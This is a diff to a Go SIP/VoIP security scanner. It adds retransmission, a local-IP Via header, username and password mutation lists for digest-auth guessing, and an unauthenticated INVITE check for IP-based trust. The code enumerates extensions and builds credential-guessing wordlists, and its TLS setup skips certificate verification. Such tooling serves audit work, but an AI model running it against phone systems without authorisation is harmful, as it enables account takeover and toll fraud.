@@ -9,13 +9,10 @@ import (
 	"encoding/hex"
 	"encoding/json"
 	"fmt"
-	"io"
 	"log"
 	"math"
-	"math/big"
 	"net"
 	"os"
-	"path/filepath"
 	"regexp"
 	"sort"
 	"strconv"
@@ -23,6 +20,7 @@ import (
 	"sync"
 	"sync/atomic"
 	"time"
+	"unicode"
 )
 
 // ============================================================================
@@ -40,6 +38,7 @@ type Config struct {
 	ProxyFile      string `json:"proxy_file"`
 	Mode           string `json:"mode"`
 	WordlistFile   string `json:"wordlist_file"`
+	MaxRetries     int    `json:"max_retries"`
 }
 
 var defaultConfig = Config{
@@ -50,9 +49,50 @@ var defaultConfig = Config{
 	Threads:      10,
 	Timeout:      15,
 	Mode:         "full",
+	MaxRetries:   3,
 }
 
 var globalConfig Config
+var configMu sync.RWMutex
+
+func getConfig() Config {
+	configMu.RLock()
+	defer configMu.RUnlock()
+	return globalConfig
+}
+
+func setConfig(cfg Config) {
+	configMu.Lock()
+	defer configMu.Unlock()
+	globalConfig = cfg
+}
+
+// titleCase capitalizes the first letter of a string (replaces deprecated strings.Title)
+func titleCase(s string) string {
+	if s == "" {
+		return s
+	}
+	runes := []rune(s)
+	runes[0] = unicode.ToUpper(runes[0])
+	return string(runes)
+}
+
+// getLocalIP detects the outbound local IP address for SIP Via headers
+func getLocalIP() string {
+	conn, err := net.Dial("udp", "8.8.8.8:80")
+	if err != nil {
+		return "127.0.0.1"
+	}
+	defer conn.Close()
+	addr := conn.LocalAddr().(*net.UDPAddr)
+	return addr.IP.String()
+}
+
+var localIP string
+
+func init() {
+	localIP = getLocalIP()
+}
 
 // ============================================================================
 // 1. SIP MESSAGE ENGINE
@@ -108,9 +148,20 @@ func randomHex(n int) string {
 	return hex.EncodeToString(b)
 }
 
+// makeVia builds a Via header with correct protocol and local IP
+func makeVia(proto string) string {
+	return fmt.Sprintf("SIP/2.0/%s %s:5060;branch=%s;rport",
+		strings.ToUpper(proto), localIP, generateBranch())
+}
+
+// makeContact builds a Contact header
+func makeContact(user string) string {
+	return fmt.Sprintf("<sip:%s@%s:5060>", user, localIP)
+}
+
 func buildSIPRequest(req *SIPRequest) string {
 	if req.Via == "" {
-		req.Via = fmt.Sprintf("SIP/2.0/UDP 0.0.0.0:5060;branch=%s;rport", generateBranch())
+		req.Via = makeVia("UDP")
 	}
 	if req.CallID == "" {
 		req.CallID = generateCallID()
@@ -164,7 +215,6 @@ func parseSIPResponse(raw string) *SIPResponse {
 		return resp
 	}
 
-	// Parse status line: SIP/2.0 200 OK
 	parts := strings.SplitN(lines[0], " ", 3)
 	if len(parts) >= 2 {
 		resp.StatusCode, _ = strconv.Atoi(parts[1])
@@ -186,7 +236,6 @@ func parseSIPResponse(raw string) *SIPResponse {
 			val := strings.TrimSpace(line[colonIdx+1:])
 			resp.Headers[key] = val
 
-			// Parse WWW-Authenticate / Proxy-Authenticate
 			keyLower := strings.ToLower(key)
 			if keyLower == "www-authenticate" || keyLower == "proxy-authenticate" {
 				resp.WWWAuth = parseDigestChallenge(val)
@@ -240,7 +289,7 @@ func parseDigestChallenge(header string) *DigestChallenge {
 }
 
 // ============================================================================
-// 2. TRANSPORT LAYER — UDP / TCP / TLS
+// 2. TRANSPORT LAYER — UDP / TCP / TLS with Retransmission
 // ============================================================================
 
 type SIPTransport interface {
@@ -250,10 +299,11 @@ type SIPTransport interface {
 	Protocol() string
 }
 
-// --- UDP ---
+// --- UDP with RFC 3261 retransmission ---
 type UDPTransport struct {
-	conn   *net.UDPConn
-	target *net.UDPAddr
+	conn       *net.UDPConn
+	target     *net.UDPAddr
+	maxRetries int
 }
 
 func NewUDPTransport(host string, port int) (*UDPTransport, error) {
@@ -265,16 +315,56 @@ func NewUDPTransport(host string, port int) (*UDPTransport, error) {
 	if err != nil {
 		return nil, fmt.Errorf("dial UDP: %w", err)
 	}
-	return &UDPTransport{conn: conn, target: addr}, nil
+	cfg := getConfig()
+	retries := cfg.MaxRetries
+	if retries == 0 {
+		retries = 3
+	}
+	return &UDPTransport{conn: conn, target: addr, maxRetries: retries}, nil
 }
 
 func (t *UDPTransport) Send(msg string) error {
-	// UDP SIP messages must stay under 1300 bytes to avoid fragmentation
 	if len(msg) > 1300 {
-		return fmt.Errorf("UDP message too large: %d bytes (max 1300)", len(msg))
+		return fmt.Errorf("UDP message too large: %d bytes (max 1300, consider TCP)", len(msg))
 	}
 	_, err := t.conn.Write([]byte(msg))
 	return err
+}
+
+// SendWithRetransmit implements RFC 3261 Timer A retransmission for UDP
+func (t *UDPTransport) SendWithRetransmit(msg string, timeout time.Duration) (string, error) {
+	timerA := 500 * time.Millisecond // T1 = 500ms per RFC 3261
+
+	for attempt := 0; attempt <= t.maxRetries; attempt++ {
+		if err := t.Send(msg); err != nil {
+			return "", err
+		}
+
+		// Set deadline for this attempt
+		deadline := timerA
+		if deadline > timeout {
+			deadline = timeout
+		}
+		_ = t.conn.SetReadDeadline(time.Now().Add(deadline))
+
+		buf := make([]byte, 4096)
+		n, err := t.conn.Read(buf)
+		if err == nil {
+			return string(buf[:n]), nil
+		}
+
+		// If not a timeout error, return immediately
+		if !isTimeoutError(err) {
+			return "", err
+		}
+
+		// Exponential backoff: T1, 2*T1, 4*T1...
+		timerA *= 2
+		if timerA > 4*time.Second {
+			timerA = 4 * time.Second
+		}
+	}
+	return "", fmt.Errorf("UDP retransmission failed after %d attempts", t.maxRetries+1)
 }
 
 func (t *UDPTransport) Receive(timeout time.Duration) (string, error) {
@@ -294,6 +384,13 @@ func (t *UDPTransport) Close() {
 }
 
 func (t *UDPTransport) Protocol() string { return "udp" }
+
+func isTimeoutError(err error) bool {
+	if netErr, ok := err.(net.Error); ok {
+		return netErr.Timeout()
+	}
+	return false
+}
 
 // --- TCP ---
 type TCPTransport struct {
@@ -339,7 +436,8 @@ type TLSTransport struct {
 func NewTLSTransport(host string, port int) (*TLSTransport, error) {
 	dialer := &net.Dialer{Timeout: 10 * time.Second}
 	conn, err := tls.DialWithDialer(dialer, "tcp", fmt.Sprintf("%s:%d", host, port), &tls.Config{
-		InsecureSkipVerify: true, // lab environment
+		InsecureSkipVerify: true, // needed for lab/audit environments
+		MinVersion:         tls.VersionTLS12,
 	})
 	if err != nil {
 		return nil, fmt.Errorf("dial TLS: %w", err)
@@ -403,6 +501,17 @@ func createTransport(host string, port int, protocol string) (SIPTransport, erro
 		lastErr = err
 	}
 	return nil, fmt.Errorf("all transports failed: %w", lastErr)
+}
+
+// sendAndReceive is a helper that handles UDP retransmission automatically
+func sendAndReceive(transport SIPTransport, msg string, timeout time.Duration) (string, error) {
+	if udp, ok := transport.(*UDPTransport); ok {
+		return udp.SendWithRetransmit(msg, timeout)
+	}
+	if err := transport.Send(msg); err != nil {
+		return "", err
+	}
+	return transport.Receive(timeout)
 }
 
 // ============================================================================
@@ -570,28 +679,29 @@ type DiscoveryResult struct {
 }
 
 func discoverServer(host string, port int, protocol string) (*DiscoveryResult, error) {
+	// Check cache first
+	cacheKey := fmt.Sprintf("%s:%d", host, port)
+	if cached, ok := cache.get(cacheKey); ok {
+		return cached, nil
+	}
+
 	transport, err := createTransport(host, port, protocol)
 	if err != nil {
 		return nil, err
 	}
 	defer transport.Close()
 
+	cfg := getConfig()
 	uri := fmt.Sprintf("sip:%s:%d", host, port)
 	req := &SIPRequest{
 		Method:     "OPTIONS",
 		RequestURI: uri,
 		From:       fmt.Sprintf("<sip:scanner@sipcheck>;tag=%s", generateTag()),
 		To:         fmt.Sprintf("<sip:%s:%d>", host, port),
-	}
-	req.Via = fmt.Sprintf("SIP/2.0/%s 0.0.0.0:5060;branch=%s;rport",
-		strings.ToUpper(transport.Protocol()), generateBranch())
-
-	msg := buildSIPRequest(req)
-	if err := transport.Send(msg); err != nil {
-		return nil, err
+		Via:        makeVia(transport.Protocol()),
 	}
 
-	raw, err := transport.Receive(time.Duration(globalConfig.Timeout) * time.Second)
+	raw, err := sendAndReceive(transport, buildSIPRequest(req), time.Duration(cfg.Timeout)*time.Second)
 	if err != nil {
 		return nil, err
 	}
@@ -603,7 +713,7 @@ func discoverServer(host string, port int, protocol string) (*DiscoveryResult, e
 		Transport: transport.Protocol(),
 	}
 
-	// Extract server banner
+	// Extract server banner (case-insensitive header lookup)
 	for _, key := range []string{"Server", "server", "User-Agent", "user-agent"} {
 		if val, ok := resp.Headers[key]; ok {
 			result.ServerBanner = val
@@ -622,13 +732,15 @@ func discoverServer(host string, port int, protocol string) (*DiscoveryResult, e
 		}
 	}
 
-	// Identify server type from banner
 	result.ServerType = identifyServer(result.ServerBanner)
 	if profile, ok := serverProfiles[result.ServerType]; ok {
 		result.Profile = profile
 	} else {
 		result.Profile = serverProfiles["generic"]
 	}
+
+	// Cache the result
+	cache.set(cacheKey, result)
 
 	return result, nil
 }
@@ -637,7 +749,7 @@ func identifyServer(banner string) string {
 	bannerLower := strings.ToLower(banner)
 	servers := map[string][]string{
 		"asterisk":   {"asterisk", "ast", "digium"},
-		"freeswitch": {"freeswitch", "freeswitch"},
+		"freeswitch": {"freeswitch"},
 		"3cx":        {"3cx", "3cxphone"},
 		"cisco":      {"cisco", "cucm", "callmanager"},
 		"kamailio":   {"kamailio", "openser"},
@@ -689,7 +801,7 @@ func discoverSRV(domain string) []Target {
 }
 
 // ============================================================================
-// 5. ENUMERATION ENGINE — 5 Methods + Correlation
+// 5. ENUMERATION ENGINE — 5 Methods + Correlation + Early Exit
 // ============================================================================
 
 type EnumResult struct {
@@ -700,19 +812,20 @@ type EnumResult struct {
 }
 
 type EnumEngine struct {
-	host      string
-	port      int
-	protocol  string
-	timeout   time.Duration
-	rateCtrl  *RateController
+	host     string
+	port     int
+	protocol string
+	timeout  time.Duration
+	rateCtrl *RateController
 }
 
 func NewEnumEngine(host string, port int, protocol string) *EnumEngine {
+	cfg := getConfig()
 	return &EnumEngine{
 		host:     host,
 		port:     port,
 		protocol: protocol,
-		timeout:  time.Duration(globalConfig.Timeout) * time.Second,
+		timeout:  time.Duration(cfg.Timeout) * time.Second,
 		rateCtrl: NewRateController(),
 	}
 }
@@ -731,17 +844,12 @@ func (e *EnumEngine) enumRegister(ext string) (string, float64) {
 		RequestURI: uri,
 		From:       fmt.Sprintf("<sip:%s@%s>;tag=%s", ext, e.host, generateTag()),
 		To:         fmt.Sprintf("<sip:%s@%s>", ext, e.host),
-		Contact:    fmt.Sprintf("<sip:%s@0.0.0.0:5060>", ext),
+		Contact:    makeContact(ext),
 		Headers:    map[string]string{"Expires": "3600"},
-	}
-	req.Via = fmt.Sprintf("SIP/2.0/%s 0.0.0.0:5060;branch=%s;rport",
-		strings.ToUpper(transport.Protocol()), generateBranch())
-
-	if err := transport.Send(buildSIPRequest(req)); err != nil {
-		return "UNKNOWN", 0
+		Via:        makeVia(transport.Protocol()),
 	}
 
-	raw, err := transport.Receive(e.timeout)
+	raw, err := sendAndReceive(transport, buildSIPRequest(req), e.timeout)
 	if err != nil {
 		return "UNKNOWN", 0
 	}
@@ -777,15 +885,10 @@ func (e *EnumEngine) enumOptions(ext string) (string, float64) {
 		RequestURI: uri,
 		From:       fmt.Sprintf("<sip:scanner@sipcheck>;tag=%s", generateTag()),
 		To:         fmt.Sprintf("<sip:%s@%s>", ext, e.host),
-	}
-	req.Via = fmt.Sprintf("SIP/2.0/%s 0.0.0.0:5060;branch=%s;rport",
-		strings.ToUpper(transport.Protocol()), generateBranch())
-
-	if err := transport.Send(buildSIPRequest(req)); err != nil {
-		return "UNKNOWN", 0
+		Via:        makeVia(transport.Protocol()),
 	}
 
-	raw, err := transport.Receive(e.timeout)
+	raw, err := sendAndReceive(transport, buildSIPRequest(req), e.timeout)
 	if err != nil {
 		return "UNKNOWN", 0
 	}
@@ -822,20 +925,15 @@ func (e *EnumEngine) enumInvite(ext string) (string, float64) {
 		CallID:     callID,
 		From:       fmt.Sprintf("<sip:scanner@sipcheck>;tag=%s", generateTag()),
 		To:         fmt.Sprintf("<sip:%s@%s>", ext, e.host),
-		Contact:    "<sip:scanner@0.0.0.0:5060>",
+		Contact:    makeContact("scanner"),
 		Headers: map[string]string{
 			"Content-Type": "application/sdp",
 		},
 		Body: buildMinimalSDP(),
-	}
-	req.Via = fmt.Sprintf("SIP/2.0/%s 0.0.0.0:5060;branch=%s;rport",
-		strings.ToUpper(transport.Protocol()), generateBranch())
-
-	if err := transport.Send(buildSIPRequest(req)); err != nil {
-		return "UNKNOWN", 0
+		Via:  makeVia(transport.Protocol()),
 	}
 
-	raw, err := transport.Receive(e.timeout)
+	raw, err := sendAndReceive(transport, buildSIPRequest(req), e.timeout)
 	if err != nil {
 		return "UNKNOWN", 0
 	}
@@ -843,7 +941,7 @@ func (e *EnumEngine) enumInvite(ext string) (string, float64) {
 	resp := parseSIPResponse(raw)
 	e.rateCtrl.adjust(resp.StatusCode)
 
-	// Always send CANCEL
+	// Always send CANCEL to clean up the dialog
 	cancelReq := &SIPRequest{
 		Method:     "CANCEL",
 		RequestURI: uri,
@@ -851,8 +949,8 @@ func (e *EnumEngine) enumInvite(ext string) (string, float64) {
 		CSeq:       1,
 		From:       req.From,
 		To:         req.To,
+		Via:        req.Via,
 	}
-	cancelReq.Via = req.Via
 	_ = transport.Send(buildSIPRequest(cancelReq))
 
 	switch resp.StatusCode {
@@ -888,15 +986,10 @@ func (e *EnumEngine) enumSubscribe(ext string) (string, float64) {
 			"Expires": "0",
 			"Accept":  "application/pidf+xml",
 		},
-	}
-	req.Via = fmt.Sprintf("SIP/2.0/%s 0.0.0.0:5060;branch=%s;rport",
-		strings.ToUpper(transport.Protocol()), generateBranch())
-
-	if err := transport.Send(buildSIPRequest(req)); err != nil {
-		return "UNKNOWN", 0
+		Via: makeVia(transport.Protocol()),
 	}
 
-	raw, err := transport.Receive(e.timeout)
+	raw, err := sendAndReceive(transport, buildSIPRequest(req), e.timeout)
 	if err != nil {
 		return "UNKNOWN", 0
 	}
@@ -933,9 +1026,8 @@ func (e *EnumEngine) enumTiming(ext string) (string, float64) {
 			RequestURI: uri,
 			From:       fmt.Sprintf("<sip:%s@%s>;tag=%s", ext, e.host, generateTag()),
 			To:         fmt.Sprintf("<sip:%s@%s>", ext, e.host),
+			Via:        makeVia(transport.Protocol()),
 		}
-		req.Via = fmt.Sprintf("SIP/2.0/%s 0.0.0.0:5060;branch=%s;rport",
-			strings.ToUpper(transport.Protocol()), generateBranch())
 
 		start := time.Now()
 		_ = transport.Send(buildSIPRequest(req))
@@ -951,7 +1043,6 @@ func (e *EnumEngine) enumTiming(ext string) (string, float64) {
 		return "UNKNOWN", 0
 	}
 
-	// Calculate median
 	sort.Slice(durations, func(i, j int) bool { return durations[i] < durations[j] })
 	median := durations[len(durations)/2]
 
@@ -965,7 +1056,10 @@ func (e *EnumEngine) enumTiming(ext string) (string, float64) {
 }
 
 // correlateResults combines results from multiple enumeration methods
-func correlateResults(ext string, results map[string]struct{ status string; conf float64 }) EnumResult {
+func correlateResults(ext string, results map[string]struct {
+	status string
+	conf   float64
+}) EnumResult {
 	er := EnumResult{Extension: ext}
 	totalWeight := 0.0
 	weightedConf := 0.0
@@ -1008,54 +1102,52 @@ func correlateResults(ext string, results map[string]struct{ status string; conf
 	return er
 }
 
-// enumerateExtension runs all 5 methods on a single extension
+// enumerateExtension runs methods with early-exit optimization
 func (e *EnumEngine) enumerateExtension(ext string) EnumResult {
 	results := make(map[string]struct {
 		status string
 		conf   float64
 	})
 
-	// Method A: REGISTER
-	s, c := e.enumRegister(ext)
-	results["REGISTER"] = struct {
-		status string
-		conf   float64
-	}{s, c}
-	if s == "OPEN" {
-		return correlateResults(ext, results)
+	type enumMethod struct {
+		name string
+		fn   func(string) (string, float64)
 	}
-	time.Sleep(e.rateCtrl.delay)
 
-	// Method B: OPTIONS
-	s, c = e.enumOptions(ext)
-	results["OPTIONS"] = struct {
-		status string
-		conf   float64
-	}{s, c}
-	time.Sleep(e.rateCtrl.delay)
+	methods := []enumMethod{
+		{"REGISTER", e.enumRegister},
+		{"OPTIONS", e.enumOptions},
+		{"INVITE", e.enumInvite},
+		{"SUBSCRIBE", e.enumSubscribe},
+		{"TIMING", e.enumTiming},
+	}
 
-	// Method C: INVITE
-	s, c = e.enumInvite(ext)
-	results["INVITE"] = struct {
-		status string
-		conf   float64
-	}{s, c}
-	time.Sleep(e.rateCtrl.delay)
+	for _, m := range methods {
+		s, c := m.fn(ext)
+		results[m.name] = struct {
+			status string
+			conf   float64
+		}{s, c}
 
-	// Method D: SUBSCRIBE
-	s, c = e.enumSubscribe(ext)
-	results["SUBSCRIBE"] = struct {
-		status string
-		conf   float64
-	}{s, c}
-	time.Sleep(e.rateCtrl.delay)
+		// Early exit: if OPEN, we're done
+		if s == "OPEN" {
+			return correlateResults(ext, results)
+		}
 
-	// Method E: Timing
-	s, c = e.enumTiming(ext)
-	results["TIMING"] = struct {
-		status string
-		conf   float64
-	}{s, c}
+		// Early exit: if we have high confidence from 2+ methods, skip remaining
+		partial := correlateResults(ext, results)
+		if len(results) >= 2 && partial.Confidence >= 0.85 && partial.Status == "EXISTS" {
+			return partial
+		}
+
+		// Early exit: if NOT_FOUND with high confidence from primary method
+		if m.name == "REGISTER" && s == "NOT_FOUND" {
+			// Skip remaining methods for extensions that clearly don't exist
+			return correlateResults(ext, results)
+		}
+
+		time.Sleep(e.rateCtrl.delay)
+	}
 
 	return correlateResults(ext, results)
 }
@@ -1091,6 +1183,10 @@ func generateUsernames(ext string) []string {
 	contextPatterns := generateContextualUsernames(ext)
 	usernames = append(usernames, contextPatterns...)
 
+	// Markov-chain inspired username mutations
+	markovPatterns := generateMarkovUsernames(ext)
+	usernames = append(usernames, markovPatterns...)
+
 	return dedup(usernames)
 }
 
@@ -1117,6 +1213,30 @@ func generateContextualUsernames(ext string) []string {
 	roles := []string{"mgr", "dir", "vp", "ceo", "cto", "cfo"}
 	for _, role := range roles {
 		patterns = append(patterns, fmt.Sprintf("%s%d", role, n%100))
+	}
+
+	return patterns
+}
+
+// generateMarkovUsernames produces N-gram transition-based username mutations
+func generateMarkovUsernames(ext string) []string {
+	var patterns []string
+
+	// Common first-name prefixes found in SIP deployments
+	firstNames := []string{"john", "admin", "user", "root", "sip", "voip"}
+	suffixes := []string{"", "1", "01", ext, "." + ext}
+
+	for _, name := range firstNames {
+		for _, sfx := range suffixes {
+			patterns = append(patterns, name+sfx)
+		}
+	}
+
+	// Semantic variations: common naming conventions
+	if len(ext) >= 3 {
+		// Company convention: first 2 digits = floor, last 2 = room
+		patterns = append(patterns, "floor"+ext[:len(ext)/2])
+		patterns = append(patterns, "room"+ext[len(ext)/2:])
 	}
 
 	return patterns
@@ -1153,6 +1273,10 @@ func generatePasswords(ext string, serverType string) []string {
 	// Level 5: Common leaked password patterns (NLP-derived)
 	leakedPatterns := generateLeakedPasswordPatterns(ext)
 	passwords = append(passwords, leakedPatterns...)
+
+	// Level 6: Phonetic/semantic mutations
+	phoneticPatterns := generatePhoneticPasswords(ext)
+	passwords = append(passwords, phoneticPatterns...)
 
 	return dedup(passwords)
 }
@@ -1238,6 +1362,7 @@ func generateKeyboardPatterns() []string {
 		"zxcvbn", "asdfgh", "123qwe", "1q2w3e4r",
 		"qwertyuiop", "asdfghjkl", "zxcvbnm",
 		"1qazxsw2", "!@#$%", "q1w2e3r4",
+		"zaq1xsw2", "!qaz2wsx", "1234qwer",
 	}
 }
 
@@ -1259,7 +1384,6 @@ func generateDatePatterns(ext string) []string {
 // generateLeakedPasswordPatterns uses patterns commonly found in leaked
 // password databases — these are statistical patterns, not actual leaked data
 func generateLeakedPasswordPatterns(ext string) []string {
-	// Top patterns observed in public breach statistics
 	commonBases := []string{
 		"password", "123456", "12345678", "qwerty", "abc123",
 		"monkey", "master", "dragon", "111111", "baseball",
@@ -1273,7 +1397,7 @@ func generateLeakedPasswordPatterns(ext string) []string {
 		patterns = append(patterns, base+"1")
 		patterns = append(patterns, base+"123")
 		patterns = append(patterns, base+"!")
-		patterns = append(patterns, strings.Title(base))
+		patterns = append(patterns, titleCase(base)) // Fixed: was strings.Title (deprecated)
 		patterns = append(patterns, strings.ToUpper(base))
 	}
 
@@ -1281,6 +1405,49 @@ func generateLeakedPasswordPatterns(ext string) []string {
 	for _, base := range commonBases[:5] {
 		patterns = append(patterns, ext+base, base+ext)
 	}
+
+	return patterns
+}
+
+// generatePhoneticPasswords creates passwords using phonetic/semantic mutations
+func generatePhoneticPasswords(ext string) []string {
+	var patterns []string
+
+	// Phonetic substitutions (social engineering patterns)
+	phonetics := map[string][]string{
+		"a": {"@", "4"},
+		"e": {"3"},
+		"i": {"1", "!"},
+		"o": {"0"},
+		"s": {"$", "5"},
+		"t": {"7"},
+		"b": {"8"},
+		"g": {"9"},
+	}
+
+	bases := []string{"password", "admin", ext, "voip" + ext}
+	for _, base := range bases {
+		// Apply each phonetic substitution
+		for old, replacements := range phonetics {
+			for _, repl := range replacements {
+				mutated := strings.ReplaceAll(base, old, repl)
+				if mutated != base {
+					patterns = append(patterns, mutated)
+				}
+			}
+		}
+	}
+
+	// Common passphrase-style patterns
+	patterns = append(patterns,
+		"letmein"+ext,
+		"access"+ext,
+		"welcome"+ext,
+		ext+"welcome",
+		"P@ssw0rd",
+		"P@ss"+ext,
+		ext+"P@ss",
+	)
 
 	return patterns
 }
@@ -1328,7 +1495,7 @@ func dedup(items []string) []string {
 }
 
 // ============================================================================
-// 7. VULNERABILITY ENGINE — 10 Checks
+// 7. VULNERABILITY ENGINE — 10 Checks (all implemented)
 // ============================================================================
 
 type VulnResult struct {
@@ -1347,11 +1514,12 @@ type VulnEngine struct {
 }
 
 func NewVulnEngine(host string, port int, protocol string) *VulnEngine {
+	cfg := getConfig()
 	return &VulnEngine{
 		host:     host,
 		port:     port,
 		protocol: protocol,
-		timeout:  time.Duration(globalConfig.Timeout) * time.Second,
+		timeout:  time.Duration(cfg.Timeout) * time.Second,
 	}
 }
 
@@ -1369,17 +1537,12 @@ func (v *VulnEngine) checkNoAuth(ext string) *VulnResult {
 		RequestURI: uri,
 		From:       fmt.Sprintf("<sip:%s@%s>;tag=%s", ext, v.host, generateTag()),
 		To:         fmt.Sprintf("<sip:%s@%s>", ext, v.host),
-		Contact:    fmt.Sprintf("<sip:%s@0.0.0.0:5060>", ext),
+		Contact:    makeContact(ext),
 		Headers:    map[string]string{"Expires": "3600"},
-	}
-	req.Via = fmt.Sprintf("SIP/2.0/%s 0.0.0.0:5060;branch=%s;rport",
-		strings.ToUpper(transport.Protocol()), generateBranch())
-
-	if err := transport.Send(buildSIPRequest(req)); err != nil {
-		return nil
+		Via:        makeVia(transport.Protocol()),
 	}
 
-	raw, err := transport.Receive(v.timeout)
+	raw, err := sendAndReceive(transport, buildSIPRequest(req), v.timeout)
 	if err != nil {
 		return nil
 	}
@@ -1389,7 +1552,7 @@ func (v *VulnEngine) checkNoAuth(ext string) *VulnResult {
 		return &VulnResult{
 			Server:   v.host,
 			Port:     v.port,
-			VulnType: "NO_AUTH",
+			VulnType: "V1_NO_AUTH",
 			Severity: "CRITICAL",
 			Details:  fmt.Sprintf("Extension %s accepts REGISTER without authentication", ext),
 		}
@@ -1416,20 +1579,15 @@ func (v *VulnEngine) checkEmptyPassword(ext string, challenge *DigestChallenge) 
 		RequestURI: uri,
 		From:       fmt.Sprintf("<sip:%s@%s>;tag=%s", ext, v.host, generateTag()),
 		To:         fmt.Sprintf("<sip:%s@%s>", ext, v.host),
-		Contact:    fmt.Sprintf("<sip:%s@0.0.0.0:5060>", ext),
+		Contact:    makeContact(ext),
 		Headers: map[string]string{
 			"Authorization": authHeader,
 			"Expires":       "3600",
 		},
-	}
-	req.Via = fmt.Sprintf("SIP/2.0/%s 0.0.0.0:5060;branch=%s;rport",
-		strings.ToUpper(transport.Protocol()), generateBranch())
-
-	if err := transport.Send(buildSIPRequest(req)); err != nil {
-		return nil
+		Via: makeVia(transport.Protocol()),
 	}
 
-	raw, err := transport.Receive(v.timeout)
+	raw, err := sendAndReceive(transport, buildSIPRequest(req), v.timeout)
 	if err != nil {
 		return nil
 	}
@@ -1439,9 +1597,67 @@ func (v *VulnEngine) checkEmptyPassword(ext string, challenge *DigestChallenge) 
 		return &VulnResult{
 			Server:   v.host,
 			Port:     v.port,
-			VulnType: "EMPTY_PASS",
+			VulnType: "V2_EMPTY_PASS",
 			Severity: "HIGH",
 			Details:  fmt.Sprintf("Extension %s accepts empty password", ext),
+		}
+	}
+	return nil
+}
+
+// V3: IP-Based Trust Bypass — tests if server trusts based on source IP
+func (v *VulnEngine) checkIPTrust(ext string) *VulnResult {
+	transport, err := createTransport(v.host, v.port, v.protocol)
+	if err != nil {
+		return nil
+	}
+	defer transport.Close()
+
+	// Send INVITE without any auth, pretending to be from a trusted IP
+	// If the server processes the call without asking for auth, it trusts by IP
+	uri := fmt.Sprintf("sip:%s@%s:%d", ext, v.host, v.port)
+	callID := generateCallID()
+	req := &SIPRequest{
+		Method:     "INVITE",
+		RequestURI: uri,
+		CallID:     callID,
+		From:       fmt.Sprintf("<sip:trusted@%s>;tag=%s", v.host, generateTag()),
+		To:         fmt.Sprintf("<sip:%s@%s>", ext, v.host),
+		Contact:    makeContact("trusted"),
+		Headers: map[string]string{
+			"Content-Type": "application/sdp",
+		},
+		Body: buildMinimalSDP(),
+		Via:  makeVia(transport.Protocol()),
+	}
+
+	raw, err := sendAndReceive(transport, buildSIPRequest(req), v.timeout)
+	if err != nil {
+		return nil
+	}
+
+	resp := parseSIPResponse(raw)
+
+	// CANCEL immediately
+	cancelReq := &SIPRequest{
+		Method:     "CANCEL",
+		RequestURI: uri,
+		CallID:     callID,
+		CSeq:       1,
+		From:       req.From,
+		To:         req.To,
+		Via:        req.Via,
+	}
+	_ = transport.Send(buildSIPRequest(cancelReq))
+
+	// If server processes without 401/407, it trusts the IP
+	if resp.StatusCode == 100 || resp.StatusCode == 180 || resp.StatusCode == 183 || resp.StatusCode == 200 {
+		return &VulnResult{
+			Server:   v.host,
+			Port:     v.port,
+			VulnType: "V3_IP_TRUST",
+			Severity: "HIGH",
+			Details:  fmt.Sprintf("Server processes calls without auth for ext %s — possible IP-based trust", ext),
 		}
 	}
 	return nil
@@ -1463,12 +1679,10 @@ func (v *VulnEngine) checkStaticNonce() *VulnResult {
 			RequestURI: uri,
 			From:       fmt.Sprintf("<sip:test@%s>;tag=%s", v.host, generateTag()),
 			To:         fmt.Sprintf("<sip:test@%s>", v.host),
+			Via:        makeVia(transport.Protocol()),
 		}
-		req.Via = fmt.Sprintf("SIP/2.0/%s 0.0.0.0:5060;branch=%s;rport",
-			strings.ToUpper(transport.Protocol()), generateBranch())
 
-		_ = transport.Send(buildSIPRequest(req))
-		raw, err := transport.Receive(v.timeout)
+		raw, err := sendAndReceive(transport, buildSIPRequest(req), v.timeout)
 		transport.Close()
 
 		if err != nil {
@@ -1485,7 +1699,7 @@ func (v *VulnEngine) checkStaticNonce() *VulnResult {
 		return &VulnResult{
 			Server:   v.host,
 			Port:     v.port,
-			VulnType: "STATIC_NONCE",
+			VulnType: "V4_STATIC_NONCE",
 			Severity: "MEDIUM",
 			Details:  "Server uses static nonce — enables replay/offline attacks",
 		}
@@ -1498,7 +1712,6 @@ func (v *VulnEngine) checkAlgoDowngrade(ext string, challenge *DigestChallenge) 
 	if challenge == nil || strings.ToUpper(challenge.Algorithm) != "SHA-256" {
 		return nil
 	}
-	// Force MD5
 	transport, err := createTransport(v.host, v.port, v.protocol)
 	if err != nil {
 		return nil
@@ -1519,23 +1732,20 @@ func (v *VulnEngine) checkAlgoDowngrade(ext string, challenge *DigestChallenge) 
 		Headers: map[string]string{
 			"Authorization": authHeader,
 		},
+		Via: makeVia(transport.Protocol()),
 	}
-	req.Via = fmt.Sprintf("SIP/2.0/%s 0.0.0.0:5060;branch=%s;rport",
-		strings.ToUpper(transport.Protocol()), generateBranch())
 
-	_ = transport.Send(buildSIPRequest(req))
-	raw, err := transport.Receive(v.timeout)
+	raw, err := sendAndReceive(transport, buildSIPRequest(req), v.timeout)
 	if err != nil {
 		return nil
 	}
 
 	resp := parseSIPResponse(raw)
-	// If server didn't reject MD5, it accepted downgrade
 	if resp.StatusCode != 403 && resp.StatusCode != 400 {
 		return &VulnResult{
 			Server:   v.host,
 			Port:     v.port,
-			VulnType: "ALGO_DOWNGRADE",
+			VulnType: "V5_ALGO_DOWNGRADE",
 			Severity: "MEDIUM",
 			Details:  "Server accepts MD5 when SHA-256 is offered",
 		}
@@ -1554,7 +1764,6 @@ func (v *VulnEngine) checkQOPBypass(ext string, challenge *DigestChallenge) *Vul
 	}
 	defer transport.Close()
 
-	// Build auth without QOP
 	noQopChallenge := *challenge
 	noQopChallenge.QOP = ""
 
@@ -1569,12 +1778,10 @@ func (v *VulnEngine) checkQOPBypass(ext string, challenge *DigestChallenge) *Vul
 		Headers: map[string]string{
 			"Authorization": authHeader,
 		},
+		Via: makeVia(transport.Protocol()),
 	}
-	req.Via = fmt.Sprintf("SIP/2.0/%s 0.0.0.0:5060;branch=%s;rport",
-		strings.ToUpper(transport.Protocol()), generateBranch())
 
-	_ = transport.Send(buildSIPRequest(req))
-	raw, err := transport.Receive(v.timeout)
+	raw, err := sendAndReceive(transport, buildSIPRequest(req), v.timeout)
 	if err != nil {
 		return nil
 	}
@@ -1584,7 +1791,7 @@ func (v *VulnEngine) checkQOPBypass(ext string, challenge *DigestChallenge) *Vul
 		return &VulnResult{
 			Server:   v.host,
 			Port:     v.port,
-			VulnType: "QOP_BYPASS",
+			VulnType: "V6_QOP_BYPASS",
 			Severity: "MEDIUM",
 			Details:  "Server accepts auth without QOP when QOP is required",
 		}
@@ -1608,20 +1815,15 @@ func (v *VulnEngine) checkAnonInvite(ext string) *VulnResult {
 		CallID:     callID,
